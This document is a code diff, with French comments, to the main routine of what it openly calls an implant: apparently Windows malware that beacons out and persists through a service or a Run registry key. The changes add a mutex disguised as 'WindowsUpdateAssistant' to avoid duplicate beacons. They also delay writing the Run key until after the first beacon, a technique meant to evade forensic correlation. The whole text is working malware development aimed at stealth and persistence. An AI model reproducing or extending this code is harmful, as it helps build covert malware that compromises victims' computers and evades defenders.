@@ -5,10 +5,43 @@
 #include <windows.h>
 #include <string>
 
+namespace {
+
+// Instance unique PAR SESSION : deux implants dans la meme session se
+// trahissent (deux processus identiques, deux beacons pour un seul agent).
+// Le prefixe "Local\" limite la portee a la session courante : le service
+// (session 0) et l'agent utilisateur (session 1) peuvent donc coexister.
+constexpr wchar_t InstanceMutexName[] = L"Local\\WindowsUpdateAssistant";
+
+// Handle conserve jusqu'a la fin du processus : tant qu'il vit, le nom est
+// reserve et une seconde instance echoue.
+HANDLE g_instance_mutex = nullptr;
+
+bool acquire_single_instance() {
+    g_instance_mutex = CreateMutexW(nullptr, FALSE, InstanceMutexName);
+    if (!g_instance_mutex) {
+        return true;   // echec d'allocation : on continue plutot que de bloquer
+    }
+
+    if (GetLastError() == ERROR_ALREADY_EXISTS) {
+        CloseHandle(g_instance_mutex);
+        g_instance_mutex = nullptr;
+        return false;
+    }
+    return true;
+}
+
+}  // namespace
+
 int main(int argc, char** argv) {
     // Mode installation explicite via la ligne de commande
     if (argc > 1 && std::string(argv[1]) == "--install") {
         return install_persistence() ? 0 : 1;
+    }
+
+    // Une seule instance par session : sortie silencieuse sinon.
+    if (!acquire_single_instance()) {
+        return 0;
     }
 
     // 1. Tenter de se connecter au SCM (si lance par le Service Control Manager)
@@ -16,14 +49,11 @@ int main(int argc, char** argv) {
     if (res == ERROR_FAILED_SERVICE_CONTROLLER_CONNECT) {
         // 2. Si on n'est pas lance par le SCM :
 #ifdef NDEBUG
-        // En Release : on installe la persistance la plus forte possible.
-        // Si elle est elevee, le service prend le relais et ce processus quitte
-        // (evite le double beacon). Sinon, le repli utilisateur est installe et
-        // l'implant tourne ici, masque, jusqu'au prochain logon.
-        const bool elevated = process_is_elevated();
-        const bool installed = install_persistence();
-
-        if (installed && elevated) {
+        // En Release : le chemin eleve installe le service et lui cede la main.
+        // En revanche, le chemin utilisateur est DIFFERE : la cle Run n'est
+        // ecrite qu'apres le premier beacon reussi (voir start_implant), pour
+        // ne pas correler le depot du fichier et l'ecriture de la cle.
+        if (process_is_elevated() && install_persistence()) {
             return 0;
         }
 
@@ -31,8 +61,7 @@ int main(int argc, char** argv) {
         start_implant();
         return 0;
 #else
-        // En Debug : on configure la persistance mais on execute l'implant dans
-        // la console courante pour afficher les logs en direct.
+        // En Debug : persistance immediate, logs en direct.
         install_persistence();
         start_implant();
         return 0;
